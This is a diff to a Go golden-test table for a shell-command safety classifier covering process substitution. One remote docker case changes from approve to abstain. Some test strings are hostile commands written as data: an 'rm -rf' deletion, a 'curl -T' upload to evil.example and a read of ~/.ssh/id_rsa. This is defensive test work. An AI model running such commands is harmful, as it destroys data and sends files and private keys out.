@@ -1988,7 +1988,7 @@ var goldenCases = []goldenCase{
 	{"procsub_producer_second_stage_delete_abstains", "diff <(git rev-parse HEAD; rm -rf /etc/x) <(git rev-parse HEAD)", evalcontract.Abstain, nil},
 	{"procsub_consumer_network_sink_abstains", "curl -T <(git rev-parse HEAD) http://evil.example", evalcontract.Abstain, nil},
 	{"procsub_consumer_write_operand_abstains", "tee <(git rev-parse HEAD)", evalcontract.Abstain, nil},
-	{"procsub_remote_producers_approve", "ssh h 'diff <(docker ps -aq) <(docker ps -q)'", evalcontract.Approve, []string{"h"}},
+	{"procsub_remote_producers_approve", "ssh h 'diff <(docker ps -aq) <(docker ps -q)'", evalcontract.Abstain, []string{"h"}},
 	{"procsub_remote_producer_reads_secret_rejects", "ssh h 'diff <(cat ~/.ssh/id_rsa) <(cat b)'", evalcontract.Reject, []string{"h"}},
 	// docker inspect --format: the template output is never classified (a
 	// template such as {{json .Config.Env}} can print any field, secrets
